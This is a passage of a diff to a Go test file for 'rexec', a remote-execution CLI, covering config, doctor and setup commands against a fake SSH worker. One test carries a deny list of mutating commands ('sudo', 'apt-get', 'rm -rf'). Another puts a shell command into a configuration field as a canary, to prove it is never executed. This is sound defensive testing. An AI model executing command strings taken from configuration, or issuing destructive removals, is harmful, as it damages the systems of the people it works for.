@@ -4,362 +4,183 @@ import (
 	"context"
 	"os"
 	"path/filepath"
-	"slices"
+	"strconv"
 	"strings"
 	"testing"
 
-	"github.com/L3DigitalNet/remote-execution/internal/lock"
+	"github.com/L3DigitalNet/remote-execution/internal/config"
 	"github.com/L3DigitalNet/remote-execution/internal/provision"
-	"github.com/L3DigitalNet/remote-execution/internal/remote"
 	"github.com/L3DigitalNet/remote-execution/internal/runlog"
+	"github.com/L3DigitalNet/remote-execution/internal/worker"
 )
 
-func TestCmdSyncSynchronizesWithoutExecuting(t *testing.T) {
-	p := newInproc(t)
+// Management and privilege-boundary proof (PV-T5-001).
+//
+// Every case here drives the real dispatcher through run(), so what is asserted
+// is the observable behavior of a whole invocation: which remote commands were
+// issued, which worker paths were removed, what the report said, and what the
+// worker store looked like afterwards. The worker protocol is answered by the
+// in-process fixture from run_test.go, while everything the management commands
+// do outside that protocol — package queries, privileged apt invocations,
+// storage and residue probes, removals — travels through the fake ssh script
+// and is therefore visible in its log.
+//
+// The negative controls are the point of most of these tests: a remedy that
+// would create a file if it were ever executed, a live-owned residue directory
+// that must survive reclamation, a doctor run that must issue no mutation at
+// all, and a worker below the capacity floor that must not reach apt.
 
-	if code := run([]string{"sync"}); code != 0 {
+// debianWorker points the fake host's /etc/os-release at Debian, which is the
+// only family schema 1 declares packages for.
+func debianWorker(t *testing.T, installed ...string) {
+	t.Helper()
+	t.Setenv("REXEC_TEST_OS_ID", "debian")
+	var b strings.Builder
+	for _, pkg := range installed {
+		b.WriteString(pkg + " installed\n")
+	}
+	t.Setenv("REXEC_TEST_DPKG_OUT", b.String())
+}
+
+// workerDirs creates the owned roots the fixture reports, so the storage and
+// residue probes have a real filesystem to measure.
+func workerDirs(t *testing.T, w *fakeWorker) {
+	t.Helper()
+	for _, dir := range []string{w.layout.Workspaces, w.layout.Tools, w.layout.Receipts, w.layout.Cache, w.layout.Temp} {
+		if err := os.MkdirAll(dir, 0o750); err != nil {
+			t.Fatalf("create worker root %s: %v", dir, err)
+		}
+	}
+}
+
+// residue creates one inactive install directory. The trailing PID is what the
+// worker's transaction names its work directory with, and it is the only
+// evidence a client has for distinguishing a live owner from an orphan.
+func residue(t *testing.T, w *fakeWorker, name string) string {
+	t.Helper()
+	dir := filepath.Join(w.layout.Temp, name)
+	if err := os.MkdirAll(dir, 0o750); err != nil {
+		t.Fatalf("create residue %s: %v", dir, err)
+	}
+	return dir
+}
+
+const orphanResidue = "0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef.999999"
+
+// liveResidue names its owner as this test process, which is by construction
+// alive, so `kill -0` succeeds and the directory must never be reclaimed.
+func liveResidue() string {
+	return "fedcba9876543210fedcba9876543210fedcba9876543210fedcba9876543210." + strconv.Itoa(os.Getpid())
+}
+
+// userLevelConfig is a surviving v0.1 user-level file whose values are all
+// distinctive strings, so "no value from this file appears" can be asserted
+// without colliding with a temporary directory name or a byte count.
+const userLevelConfig = "[default]\nhost = \"user-level-host.invalid\"\n" +
+	"remote_state_root = \"/srv/user-level-state-marker\"\n"
+
+var userLevelMarkers = []string{"user-level-host.invalid", "user-level-state-marker"}
+
+// userConfigBytes returns the surviving v0.1 user-level configuration the
+// harness seeds, which several tests use to prove nothing writes to it.
+func userConfigBytes(t *testing.T, p *inproc) string {
+	t.Helper()
+	data, err := os.ReadFile(filepath.Join(p.config, "rexec", "config.toml")) // #nosec G304 -- test sandbox path.
+	if err != nil {
+		t.Fatalf("read seeded user configuration: %v", err)
+	}
+	return string(data)
+}
+
+// ---- config show and config init ----
+
+func TestConfigShowRendersEffectiveConfigurationWithoutMutating(t *testing.T) {
+	p := newInproc(t)
+	p.rootConfig(t, "\n[execution]\njobs = 12\n")
+
+	if code := run([]string{"config", "show"}); code != 0 {
 		t.Fatalf("exit status = %d, want 0", code)
 	}
 	stdout, _ := p.output()
-	if !strings.Contains(stdout, "synchronized "+fakeHost+":") {
-		t.Errorf("stdout = %q, want the synchronization report", stdout)
-	}
-	if !strings.Contains(stdout, "pass(es)") {
-		t.Errorf("stdout = %q, want the pass count", stdout)
-	}
-	if !strings.Contains(p.rsyncCommands(t), "--itemize-changes") {
-		t.Errorf("rsync log = %q, want a convergence pass", p.rsyncCommands(t))
-	}
-}
-
-func TestCmdSyncReportsFailures(t *testing.T) {
-	for _, tc := range []struct {
-		name     string
-		env      map[string]string
-		wantCode int
-		wantErr  string
-	}{
-		{
-			name:     "unreachable host",
-			env:      map[string]string{"REXEC_TEST_SSH_FAIL": "1"},
-			wantCode: remote.ExitRemoteUnavailable,
-			wantErr:  "preflight",
-		},
-		{
-			name:     "rsync failure",
-			env:      map[string]string{"REXEC_TEST_RSYNC_EXIT": "12"},
-			wantCode: remote.ExitSyncFailure,
-			wantErr:  "synchronization failed after",
-		},
+	for _, want := range []string{
+		"schema = 1 (file)",
+		"remote.host = " + fakeHost + " (file)",
+		"execution.jobs = 12 (file)",
+		"ssh.connect_timeout_seconds = 1 (file)",
+		"sync.max_passes = 3 (default)",
+		"logging.enabled = true (default)",
 	} {
-		t.Run(tc.name, func(t *testing.T) {
-			p := newInproc(t)
-			for name, value := range tc.env {
-				t.Setenv(name, value)
-			}
-
-			if code := run([]string{"sync"}); code != tc.wantCode {
-				t.Errorf("exit status = %d, want %d", code, tc.wantCode)
-			}
-			_, stderr := p.output()
-			if !strings.Contains(stderr, tc.wantErr) {
-				t.Errorf("stderr = %q, want it to contain %q", stderr, tc.wantErr)
-			}
-		})
-	}
-}
-
-func TestCmdSyncFailsFastOnABusyWorkspace(t *testing.T) {
-	p := newInproc(t)
-	holdWorkspaceLock(t)
-
-	if code := run([]string{"sync", "--no-wait"}); code != remote.ExitClientFailure {
-		t.Errorf("exit status = %d, want %d (ExitClientFailure)", code, remote.ExitClientFailure)
-	}
-	_, stderr := p.output()
-	if !strings.Contains(stderr, "is busy") {
-		t.Errorf("stderr = %q, want the busy-workspace diagnostic", stderr)
-	}
-}
-
-// `rexec path` must answer from local information alone, because it is used in
-// editor tasks and shell prompts where a connection timeout is unacceptable.
-func TestCmdPathPerformsNoSSH(t *testing.T) {
-	p := newInproc(t)
-	a := newTestApp(t)
-
-	if code := run([]string{"path"}); code != 0 {
-		t.Fatalf("exit status = %d, want 0", code)
-	}
-	stdout, stderr := p.output()
-	line := strings.TrimSpace(stdout)
-	if !strings.Contains(line, a.id) || !strings.HasSuffix(line, "/worktree") {
-		t.Errorf("path = %q, want the workspace worktree path for id %q", line, a.id)
+		if !strings.Contains(stdout, want) {
+			t.Errorf("config show = %q, want a line containing %q", stdout, want)
+		}
 	}
 	if got := p.sshCommands(t); got != "" {
-		t.Errorf("path contacted the host: %q", got)
-	}
-	// The unexpanded tilde is only meaningful once the account it belongs to is
-	// named, so the default configuration must print that note.
-	if !strings.Contains(stderr, "home directory of the ssh user") {
-		t.Errorf("stderr = %q, want the tilde note", stderr)
+		t.Errorf("config show contacted the worker: %q", got)
 	}
 }
 
-func TestCmdPathOmitsTheTildeNoteForAbsoluteRoots(t *testing.T) {
+// DR-001 makes the root file plus compiled defaults the whole of effective
+// configuration, so a user-level file may not contribute one value.
+func TestConfigShowContributesNothingFromAUserLevelFile(t *testing.T) {
 	p := newInproc(t)
-	p.writeConfig(t, "[default]\nhost = \""+fakeHost+"\"\nremote_state_root = \"/srv/state\"\n")
+	p.rootConfig(t, "")
+	p.writeConfig(t, userLevelConfig)
 
-	if code := run([]string{"path"}); code != 0 {
-		t.Fatalf("exit status = %d, want 0", code)
-	}
-	stdout, stderr := p.output()
-	if !strings.HasPrefix(strings.TrimSpace(stdout), "/srv/state/") {
-		t.Errorf("path = %q, want it under the configured state root", stdout)
-	}
-	if strings.Contains(stderr, "home directory of the ssh user") {
-		t.Errorf("stderr = %q, want no tilde note", stderr)
-	}
-}
-
-func TestCmdPathFailsOutsideAGitRepository(t *testing.T) {
-	newInproc(t)
-	t.Chdir(t.TempDir())
-
-	if code := run([]string{"path"}); code != remote.ExitClientFailure {
-		t.Errorf("exit status = %d, want %d (ExitClientFailure)", code, remote.ExitClientFailure)
-	}
-}
-
-func TestCmdCleanRemovesTheSelectedTargets(t *testing.T) {
-	for _, tc := range []struct {
-		name        string
-		args        []string
-		wantRemoved []string
-		wantKept    []string
-	}{
-		{
-			name:        "default removes the worktree only",
-			args:        []string{"clean"},
-			wantRemoved: []string{"/worktree"},
-			wantKept:    []string{".cache/rexec"},
-		},
-		{
-			name:        "cache removes the cache only",
-			args:        []string{"clean", "--cache"},
-			wantRemoved: []string{".cache/rexec"},
-			wantKept:    []string{"/worktree"},
-		},
-		{
-			name:        "all removes both",
-			args:        []string{"clean", "--all"},
-			wantRemoved: []string{"/worktree", ".cache/rexec"},
-		},
-	} {
-		t.Run(tc.name, func(t *testing.T) {
-			p := newInproc(t)
-
-			if code := run(tc.args); code != 0 {
-				t.Fatalf("exit status = %d, want 0", code)
-			}
-			stdout, _ := p.output()
-			removals := removalLines(stdout)
-			for _, want := range tc.wantRemoved {
-				if !strings.Contains(removals, want) {
-					t.Errorf("removals = %q, want one naming %q", removals, want)
-				}
-			}
-			for _, unwanted := range tc.wantKept {
-				if strings.Contains(removals, unwanted) {
-					t.Errorf("removals = %q, want nothing naming %q", removals, unwanted)
-				}
-			}
-			if !strings.Contains(p.sshCommands(t), "rm -rf --") {
-				t.Errorf("ssh log = %q, want the removal command", p.sshCommands(t))
-			}
-		})
-	}
-}
-
-// removalLines keeps only the "removing host:path" lines, so an assertion about
-// what was removed cannot be satisfied by an unrelated diagnostic.
-func removalLines(stdout string) string {
-	var kept []string
-	for line := range strings.SplitSeq(stdout, "\n") {
-		if strings.HasPrefix(line, "removing ") {
-			kept = append(kept, line)
-		}
-	}
-	return strings.Join(kept, "\n")
-}
-
-func TestCmdCleanRequiresAReachableHost(t *testing.T) {
-	newInproc(t)
-	t.Setenv("REXEC_TEST_SSH_FAIL", "1")
-
-	if code := run([]string{"clean"}); code != remote.ExitRemoteUnavailable {
-		t.Errorf("exit status = %d, want %d (ExitRemoteUnavailable)", code, remote.ExitRemoteUnavailable)
-	}
-}
-
-// Every removal is validated against the configured root before any command is
-// built, so the path that reaches `rm -rf` must lie under it.
-func TestCmdCleanRemovesOnlyUnderTheConfiguredRoot(t *testing.T) {
-	p := newInproc(t)
-	p.writeConfig(t, "[default]\nhost = \""+fakeHost+"\"\nremote_state_root = \"/srv/state\"\n")
-
-	if code := run([]string{"clean"}); code != 0 {
-		t.Fatalf("exit status = %d, want 0", code)
-	}
-	if !strings.Contains(p.sshCommands(t), "/srv/state/workspaces/") {
-		t.Errorf("ssh log = %q, want the removal under the configured root", p.sshCommands(t))
-	}
-}
-
-func TestCmdDoctorReportsReady(t *testing.T) {
-	p := newInproc(t)
-	p.hostConfig(t, "\n[provision]\nenabled = false\n")
-
-	if code := run([]string{"doctor"}); code != 0 {
+	if code := run([]string{"config", "show"}); code != 0 {
 		t.Fatalf("exit status = %d, want 0", code)
 	}
 	stdout, _ := p.output()
-	for _, want := range []string{
-		"[ok] git available locally",
-		"[ok] ssh host " + fakeHost + " reachable",
-		"[ok] noninteractive ssh (BatchMode) works",
-		"[ok] rsync available on " + fakeHost,
-		"[ok] remote state root writable",
-		"[ok] remote disk space for",
-		"[ok] remote OS: Fedora Linux 42 (Test)",
-		"[ok] remote logical CPUs:",
-		"[ok] provisioning disabled",
-		"\nready\n",
-	} {
-		if !strings.Contains(stdout, want) {
-			t.Errorf("doctor report = %q, want a line containing %q", stdout, want)
+	for _, unwanted := range userLevelMarkers {
+		if strings.Contains(stdout, unwanted) {
+			t.Errorf("config show = %q, want no user-level value %q", stdout, unwanted)
 		}
 	}
 }
 
-func TestCmdDoctorSkipsRemoteChecksWithoutAConnection(t *testing.T) {
+func TestConfigInitWritesOnlyTheRootConfiguration(t *testing.T) {
 	p := newInproc(t)
-	t.Setenv("REXEC_TEST_SSH_FAIL", "1")
+	// The sandbox carries a surviving v0.1 user-level file. `config init` writes
+	// exactly one file, so that one must be byte-identical afterwards.
+	before := userConfigBytes(t, p)
 
-	if code := run([]string{"doctor"}); code != remote.ExitClientFailure {
-		t.Errorf("exit status = %d, want %d (ExitClientFailure)", code, remote.ExitClientFailure)
-	}
-	stdout, _ := p.output()
-	if !strings.Contains(stdout, "[skip] remaining remote checks") {
-		t.Errorf("doctor report = %q, want the skip line naming the missing connection", stdout)
-	}
-	if !strings.Contains(stdout, "\nnot ready\n") {
-		t.Errorf("doctor report = %q, want the not-ready verdict", stdout)
-	}
-}
-
-func TestCmdDoctorReportsALocalWorkspaceFailure(t *testing.T) {
-	p := newInproc(t)
-	t.Chdir(t.TempDir())
-
-	if code := run([]string{"doctor"}); code != remote.ExitClientFailure {
-		t.Errorf("exit status = %d, want %d (ExitClientFailure)", code, remote.ExitClientFailure)
-	}
-	stdout, _ := p.output()
-	if !strings.Contains(stdout, "[fail] local workspace") {
-		t.Errorf("doctor report = %q, want the local workspace failure", stdout)
-	}
-}
-
-func TestCmdDoctorReportsProvisioningDrift(t *testing.T) {
-	p := newInproc(t)
-	p.hostConfig(t, "\n[provision.fedora]\npackages = [\"make\", \"absent-package\"]\n")
-	// rpm reports only the installed names, so the other declared package is
-	// missing and `rexec setup` would change the host.
-	t.Setenv("REXEC_TEST_RPM_OUT", "make\n")
-
-	if code := run([]string{"doctor"}); code != remote.ExitClientFailure {
-		t.Errorf("exit status = %d, want %d (ExitClientFailure)", code, remote.ExitClientFailure)
-	}
-	stdout, _ := p.output()
-	for _, want := range []string{
-		"[ok] declared requirements: 2 package(s), 0 tool(s)",
-		"[fail] baseline system packages missing: absent-package",
-		"[fail] `rexec setup` would change " + fakeHost,
-		"\nnot ready\n",
-	} {
-		if !strings.Contains(stdout, want) {
-			t.Errorf("doctor report = %q, want a line containing %q", stdout, want)
-		}
-	}
-}
-
-func TestCmdDoctorReportsAConvergedProvisioningPlan(t *testing.T) {
-	p := newInproc(t)
-	p.hostConfig(t, "\n[provision.fedora]\npackages = [\"make\"]\n\n[provision.tools.git]\nprobe = \"true\"\n")
-	t.Setenv("REXEC_TEST_RPM_OUT", "make\n")
-
-	if code := run([]string{"doctor"}); code != 0 {
+	if code := run([]string{"config", "init"}); code != 0 {
 		t.Fatalf("exit status = %d, want 0", code)
 	}
-	stdout, _ := p.output()
-	for _, want := range []string{
-		"[ok] baseline system packages installed (1)",
-		"[ok] shared toolchain commands present (1)",
-		"[ok] `rexec setup` would make no changes",
-		"\nready\n",
-	} {
-		if !strings.Contains(stdout, want) {
-			t.Errorf("doctor report = %q, want a line containing %q", stdout, want)
-		}
+	root := filepath.Join(p.repo, config.RootFileName)
+	if _, err := os.Stat(root); err != nil {
+		t.Fatalf("stat %s: %v", root, err)
+	}
+	if userConfigBytes(t, p) != before {
+		t.Error("config init modified the surviving user-level configuration")
+	}
+
+	// The template must be a document this release's own parser accepts:
+	// scaffolding that rexec rejects is worse than no scaffolding.
+	if _, err := config.LoadRoot(p.repo); err != nil {
+		t.Errorf("the written template does not load: %v", err)
 	}
 }
 
-// An unsupported distribution is reported as one failed check rather than
-// aborting the whole report, and it names what was detected.
-func TestCmdDoctorReportsAnUnsupportedHost(t *testing.T) {
+func TestConfigInitReplacesOnlyWithForce(t *testing.T) {
 	p := newInproc(t)
-	t.Setenv("REXEC_TEST_OS_ID", "arch")
+	p.rootConfig(t, "")
 
-	if code := run([]string{"doctor"}); code != remote.ExitClientFailure {
-		t.Errorf("exit status = %d, want %d (ExitClientFailure)", code, remote.ExitClientFailure)
+	if code := run([]string{"config", "init"}); code == 0 {
+		t.Error("config init replaced an existing root configuration without --force")
 	}
-	stdout, _ := p.output()
-	if !strings.Contains(stdout, "[fail] provisioning provider") {
-		t.Errorf("doctor report = %q, want the provider failure", stdout)
-	}
-	if !strings.Contains(stdout, `arch`) {
-		t.Errorf("doctor report = %q, want the detected distribution named", stdout)
+	if code := run([]string{"config", "init", "--force"}); code != 0 {
+		t.Errorf("config init --force exit status = %d, want 0", code)
 	}
 }
 
-// An /etc/os-release that carries no ID field is reported as a failed check
-// rather than as an empty OS name. doctor reads and parses the file instead of
-// sourcing it, so an unusable one surfaces here as a parse error.
-func TestCmdDoctorReportsAnUnparseableOSRelease(t *testing.T) {
-	p := newInproc(t)
-	t.Setenv("REXEC_TEST_OS_RELEASE", "VERSION_ID=42\n")
+// ---- doctor ----
 
-	if code := run([]string{"doctor"}); code != remote.ExitClientFailure {
-		t.Errorf("exit status = %d, want %d (ExitClientFailure)", code, remote.ExitClientFailure)
-	}
-	stdout, _ := p.output()
-	if !strings.Contains(stdout, "[fail] remote OS:") {
-		t.Errorf("doctor report = %q, want a failed remote OS check", stdout)
-	}
-	if !strings.Contains(stdout, "no ID field") {
-		t.Errorf("doctor report = %q, want the parse failure named", stdout)
-	}
-}
-
-// A Debian host must be dispatched to the Debian provider, and the declared
-// requirement count must be the family's own list rather than the cross-family
-// union.
-func TestCmdDoctorUsesTheDetectedFamily(t *testing.T) {
+func TestDoctorReportsAReadyWorker(t *testing.T) {
 	p := newInproc(t)
-	t.Setenv("REXEC_TEST_OS_ID", "debian")
-	t.Setenv("REXEC_TEST_DPKG_OUT", "build-essential installed\n")
-	p.hostConfig(t, "\n[provision.fedora]\npackages = [\"gcc-c++\"]\n\n[provision.debian]\npackages = [\"build-essential\"]\n")
+	p.rootConfig(t, "\n[provision.debian]\npackages = [\"rsync\"]\n")
+	w := installFakeWorker(t)
+	workerDirs(t, w)
+	debianWorker(t, "rsync")
 
 	if code := run([]string{"doctor"}); code != 0 {
 		stdout, stderr := p.output()
@@ -367,8 +188,15 @@ func TestCmdDoctorUsesTheDetectedFamily(t *testing.T) {
 	}
 	stdout, _ := p.output()
 	for _, want := range []string{
-		"declared requirements: 1 package(s), 0 tool(s) for debian",
-		"not applicable on this host family: gcc-c++",
+		"[ok] git available locally",
+		"[ok] root configuration",
+		"[ok] worker " + fakeHost + " reachable",
+		"[ok] worker baseline compatible",
+		"[ok] worker roots reported",
+		"[ok] storage on the worker tool volume",
+		"[ok] declared debian packages installed",
+		"remote git metadata is absent",
+		"\nready\n",
 	} {
 		if !strings.Contains(stdout, want) {
 			t.Errorf("doctor report = %q, want a line containing %q", stdout, want)
@@ -376,584 +204,563 @@ func TestCmdDoctorUsesTheDetectedFamily(t *testing.T) {
 	}
 }
 
-func TestRemoteFreeSpace(t *testing.T) {
-	for _, tc := range []struct {
-		name    string
-		dfOut   string
-		want    string
-		wantErr string
-	}{
-		{
-			name:  "reports binary GiB",
-			dfOut: "Filesystem 1024-blocks Used Available Capacity Mounted on\n/dev/sda1 100000000 40000000 2097152 40% /\n",
-			want:  "2.0 GiB available",
-		},
-		{
-			name:    "rejects a header-only report",
-			dfOut:   "Filesystem 1024-blocks Used Available Capacity Mounted on\n",
-			wantErr: "unexpected df output",
-		},
-		{
-			name:    "rejects a truncated row",
-			dfOut:   "Filesystem 1024-blocks\n/dev/sda1 100000000\n",
-			wantErr: "unexpected df output",
-		},
-		{
-			name:    "rejects a non-numeric available field",
-			dfOut:   "Filesystem 1024-blocks Used Available Capacity\n/dev/sda1 1 2 plenty 40%\n",
-			wantErr: "unexpected df available field",
-		},
-	} {
-		t.Run(tc.name, func(t *testing.T) {
-			newInproc(t)
-			t.Setenv("REXEC_TEST_DF_OUT", tc.dfOut)
-			a := newTestApp(t)
-
-			got, err := remoteFreeSpace(context.Background(), a, "/srv")
-			switch {
-			case tc.wantErr != "":
-				if err == nil || !strings.Contains(err.Error(), tc.wantErr) {
-					t.Fatalf("err = %v, want it to contain %q", err, tc.wantErr)
-				}
-			case err != nil:
-				t.Fatalf("remoteFreeSpace: %v", err)
-			case got != tc.want:
-				t.Errorf("free space = %q, want %q", got, tc.want)
-			}
-		})
-	}
-}
-
-func TestRemoteFreeSpaceReportsProbeFailure(t *testing.T) {
-	newInproc(t)
-	a := newTestApp(t)
-	t.Setenv("REXEC_TEST_SSH_FAIL", "1")
-
-	if _, err := remoteFreeSpace(context.Background(), a, "/srv"); err == nil {
-		t.Fatal("remoteFreeSpace succeeded with a failing transport")
-	}
-}
-
-func TestChecklistRecordsOutcomes(t *testing.T) {
-	var out strings.Builder
-	c := &checklist{out: &out}
-
-	c.ok("everything is %s", "fine")
-	c.skip("nothing to do")
-	if c.failed {
-		t.Error("an ok/skip checklist reported failure")
-	}
-	c.report("labelled check", nil, " (detail)")
-	c.report("broken check", errUnusable, "")
-	if !c.failed {
-		t.Error("a reported error did not mark the checklist failed")
-	}
-
-	want := "[ok] everything is fine\n[skip] nothing to do\n[ok] labelled check (detail)\n[fail] broken check: unusable\n"
-	if out.String() != want {
-		t.Errorf("checklist = %q, want %q", out.String(), want)
-	}
-}
-
-// errUnusable is a fixed error for the checklist formatting assertion above.
-var errUnusable = errStub("unusable")
-
-type errStub string
-
-func (e errStub) Error() string { return string(e) }
-
-func TestCmdSetupCheckReportsConvergence(t *testing.T) {
+// FR-003: an existing user-level file is reported so a migrating user knows it
+// is still on disk, and reported as inactive so nobody believes it is read.
+func TestDoctorReportsAUserConfigurationAsPresentButInactive(t *testing.T) {
 	p := newInproc(t)
-	p.hostConfig(t, "\n[provision.fedora]\npackages = [\"make\"]\n")
-	t.Setenv("REXEC_TEST_RPM_OUT", "make\n")
+	p.rootConfig(t, "")
+	p.writeConfig(t, userLevelConfig)
+	w := installFakeWorker(t)
+	workerDirs(t, w)
+	debianWorker(t)
 
-	if code := run([]string{"setup", "--check"}); code != 0 {
-		t.Fatalf("exit status = %d, want 0", code)
-	}
+	run([]string{"doctor"})
 	stdout, _ := p.output()
-	for _, want := range []string{"host " + fakeHost + ":", "already installed: make", "converged"} {
-		if !strings.Contains(stdout, want) {
-			t.Errorf("setup output = %q, want it to contain %q", stdout, want)
+	if !strings.Contains(stdout, "present but inactive") {
+		t.Errorf("doctor report = %q, want the inactive user-configuration line", stdout)
+	}
+	for _, unwanted := range userLevelMarkers {
+		if strings.Contains(stdout, unwanted) {
+			t.Errorf("doctor report = %q, want no user-level value %q", stdout, unwanted)
 		}
 	}
-	if strings.Contains(p.sshCommands(t), "sudo") {
-		t.Errorf("--check attempted a privileged command: %q", p.sshCommands(t))
-	}
 }
 
-func TestCmdSetupCheckReportsDrift(t *testing.T) {
-	for _, tc := range []struct {
-		name    string
-		extra   string
-		wantOut string
-	}{
-		{
-			name:    "missing package",
-			extra:   "\n[provision.fedora]\npackages = [\"absent-package\"]\n",
-			wantOut: "install packages: absent-package",
-		},
-		{
-			name:    "missing tool with installed packages",
-			extra:   "\n[provision.fedora]\npackages = [\"make\"]\n\n[provision.tools.absent-tool]\nprobe = \"false\"\n",
-			wantOut: "missing tools: absent-tool",
-		},
-	} {
-		t.Run(tc.name, func(t *testing.T) {
-			p := newInproc(t)
-			p.hostConfig(t, tc.extra)
-			t.Setenv("REXEC_TEST_RPM_OUT", "make\n")
-
-			if code := run([]string{"setup", "--check"}); code != exitSetupDrift {
-				t.Errorf("exit status = %d, want %d (exitSetupDrift)", code, exitSetupDrift)
-			}
-			stdout, _ := p.output()
-			for _, want := range []string{tc.wantOut, "drift: `rexec setup` would change this host"} {
-				if !strings.Contains(stdout, want) {
-					t.Errorf("setup output = %q, want it to contain %q", stdout, want)
-				}
-			}
-			if strings.Contains(p.sshCommands(t), "sudo") {
-				t.Errorf("--check attempted a privileged command: %q", p.sshCommands(t))
-			}
-		})
-	}
-}
-
-func TestCmdSetupUpgradeListsTheDeclaredBaseline(t *testing.T) {
+// AW-002: doctor performs applicable checks without installing, upgrading,
+// cleaning, or executing anything.
+func TestDoctorMutatesNothing(t *testing.T) {
 	p := newInproc(t)
-	p.hostConfig(t, "\n[provision.fedora]\npackages = [\"make\"]\n")
-	t.Setenv("REXEC_TEST_RPM_OUT", "make\n")
+	p.rootConfig(t, "\n[tools]\ngo = \"1.26.5\"\n\n[provision.debian]\npackages = [\"cmake\"]\n")
+	w := installFakeWorker(t)
+	workerDirs(t, w)
+	debianWorker(t)
+	orphan := residue(t, w, orphanResidue)
 
-	if code := run([]string{"setup", "--upgrade"}); code != 0 {
-		t.Fatalf("exit status = %d, want 0", code)
+	run([]string{"doctor"})
+	commands := p.sshCommands(t)
+	for _, forbidden := range []string{"sudo", "apt-get", "rm -rf", "mkdir", "mise"} {
+		if strings.Contains(commands, forbidden) {
+			t.Errorf("doctor issued %q: %s", forbidden, commands)
+		}
+	}
+	if w.coldInstalls() != 0 {
+		t.Errorf("doctor performed %d cold installs, want 0", w.coldInstalls())
+	}
+	if _, err := os.Stat(orphan); err != nil {
+		t.Errorf("doctor removed inactive residue: %v", err)
+	}
+}
+
+// FR-013 and FR-015 of the worker specification: every ownership category is
+// sized, the capacity floor is named, and residue is classified by owner
+// without being touched.
+func TestDoctorReportsStorageCategoriesAndResidueOwnership(t *testing.T) {
+	p := newInproc(t)
+	p.rootConfig(t, "")
+	w := installFakeWorker(t)
+	workerDirs(t, w)
+	debianWorker(t)
+	residue(t, w, orphanResidue)
+	residue(t, w, liveResidue())
+
+	run([]string{"doctor"})
+	stdout, _ := p.output()
+	for _, want := range []string{
+		"workspaces",
+		"tools",
+		"receipts",
+		"caches",
+		"residue",
+		"5.0 GiB",
+		"1 orphan",
+		"1 with a live owner",
+	} {
+		if !strings.Contains(stdout, want) {
+			t.Errorf("doctor report = %q, want a storage line containing %q", stdout, want)
+		}
+	}
+}
+
+// doctor degrades rather than aborts: a missing local prerequisite is reported
+// as its own failed check and the run still reaches a verdict, because a partial
+// report is what tells the user which half of the environment is broken.
+func TestDoctorReportsEachFailedCheckAndStillConcludes(t *testing.T) {
+	p := newInproc(t)
+	p.rootConfig(t, "")
+	w := installFakeWorker(t)
+	workerDirs(t, w)
+	restrictPATH(t)
+
+	if code := run([]string{"doctor"}); code != statusClientOrCancelled {
+		t.Errorf("exit status = %d, want %d (not ready)", code, statusClientOrCancelled)
 	}
 	stdout, _ := p.output()
-	if !strings.Contains(stdout, "upgrade packages: make") {
-		t.Errorf("setup output = %q, want the upgrade plan", stdout)
-	}
-	if !strings.Contains(stdout, "[ok] package make: installed") {
-		t.Errorf("setup output = %q, want the verification result", stdout)
-	}
-	if !strings.Contains(stdout, fakeHost+" is converged") {
-		t.Errorf("setup output = %q, want the converged verdict", stdout)
-	}
-	if !strings.Contains(p.sshCommands(t), "dnf") {
-		t.Errorf("ssh log = %q, want the upgrade to have been applied", p.sshCommands(t))
+	for _, want := range []string{"[fail] rsync available locally", "\nnot ready\n"} {
+		if !strings.Contains(stdout, want) {
+			t.Errorf("doctor report = %q, want a line containing %q", stdout, want)
+		}
 	}
 }
 
-// Convergence that leaves a declared requirement unmet is a configuration gap,
-// not a failed operation, so it gets its own exit status.
-func TestCmdSetupReportsUnsatisfiedRequirements(t *testing.T) {
-	for _, tc := range []struct {
-		name    string
-		extra   string
-		wantOut string
-	}{
-		{
-			name:    "a tool with no install recipe",
-			extra:   "\n[provision.tools.absent-tool]\nprobe = \"false\"\n",
-			wantOut: "declared tools are still absent",
-		},
-		{
-			name:    "a package the install did not provide",
-			extra:   "\n[provision.fedora]\npackages = [\"absent-package\"]\n",
-			wantOut: "[fail] package absent-package: not installed",
-		},
-	} {
-		t.Run(tc.name, func(t *testing.T) {
-			p := newInproc(t)
-			p.hostConfig(t, tc.extra)
-
-			if code := run([]string{"setup"}); code != exitSetupUnsatisfied {
-				t.Errorf("exit status = %d, want %d (exitSetupUnsatisfied)", code, exitSetupUnsatisfied)
-			}
-			stdout, stderr := p.output()
-			if !strings.Contains(stdout+stderr, tc.wantOut) {
-				t.Errorf("setup output = %q / %q, want it to contain %q", stdout, stderr, tc.wantOut)
-			}
-		})
-	}
-}
-
-func TestCmdSetupRefusesWhenProvisioningIsDisabled(t *testing.T) {
+// FR-014: a remedy is display text. The remedy below would create a file if any
+// code path ever handed it to a shell, and that file is the canary.
+func TestDoctorDisplaysRemediesWithoutExecutingThem(t *testing.T) {
 	p := newInproc(t)
-	p.hostConfig(t, "\n[provision]\nenabled = false\n")
+	canaryPath := filepath.Join(t.TempDir(), "remedy-executed")
+	p.rootConfig(t, "\n[project.requirements]\n\".venv\" = \"touch "+canaryPath+"\"\n")
+	w := installFakeWorker(t)
+	workerDirs(t, w)
+	debianWorker(t)
 
-	if code := run([]string{"setup"}); code != remote.ExitClientFailure {
-		t.Errorf("exit status = %d, want %d (ExitClientFailure)", code, remote.ExitClientFailure)
+	if code := run([]string{"doctor"}); code == 0 {
+		t.Error("doctor reported ready with a missing project requirement")
 	}
-	_, stderr := p.output()
-	if !strings.Contains(stderr, "provisioning is disabled") {
-		t.Errorf("stderr = %q, want the disabled-provisioning diagnostic", stderr)
+	stdout, _ := p.output()
+	if !strings.Contains(stdout, ".venv") || !strings.Contains(stdout, "touch "+canaryPath) {
+		t.Errorf("doctor report = %q, want the missing requirement and its remedy", stdout)
 	}
-	if got := p.sshCommands(t); got != "" {
-		t.Errorf("a disabled setup contacted the host: %q", got)
-	}
-}
-
-func TestCmdSetupRequiresAReachableHost(t *testing.T) {
-	newInproc(t)
-	t.Setenv("REXEC_TEST_SSH_FAIL", "1")
-
-	if code := run([]string{"setup"}); code != remote.ExitRemoteUnavailable {
-		t.Errorf("exit status = %d, want %d (ExitRemoteUnavailable)", code, remote.ExitRemoteUnavailable)
+	if _, err := os.Stat(canaryPath); !os.IsNotExist(err) {
+		t.Fatalf("a configured remedy was executed (stat error: %v)", err)
 	}
 }
 
-func TestCmdSetupRefusesAnUnsupportedHost(t *testing.T) {
+// ---- setup: check ----
+
+func TestSetupCheckReportsDriftWithoutMutating(t *testing.T) {
 	p := newInproc(t)
-	t.Setenv("REXEC_TEST_OS_ID", "arch")
+	p.rootConfig(t, "\n[tools]\ngo = \"1.26.5\"\n\n[provision.debian]\npackages = [\"cmake\"]\n")
